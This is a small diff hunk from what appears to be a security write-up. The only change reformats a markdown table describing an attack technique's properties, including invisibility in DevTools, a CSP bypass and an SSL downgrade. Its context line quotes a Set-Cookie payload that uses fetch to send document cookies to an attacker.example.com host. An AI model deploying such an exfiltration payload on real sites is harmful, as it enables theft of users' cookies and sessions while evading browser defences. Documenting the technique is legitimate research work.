@@ -99,7 +99,7 @@ Set-Cookie: SMAP_COMMAND=fetch('https://attacker.example.com/data?t='+document.c
 ## Key Technical Details
 
 | Property | Behaviour |
-|---|---|
+| --- | --- |
 | Visibility | Invisible in DevTools Network panel |
 | CSP | Bypasses `default-src`, `connect-src`, `script-src` |
 | Protocol | HTTP from HTTPS page (SSL downgrade permitted) |
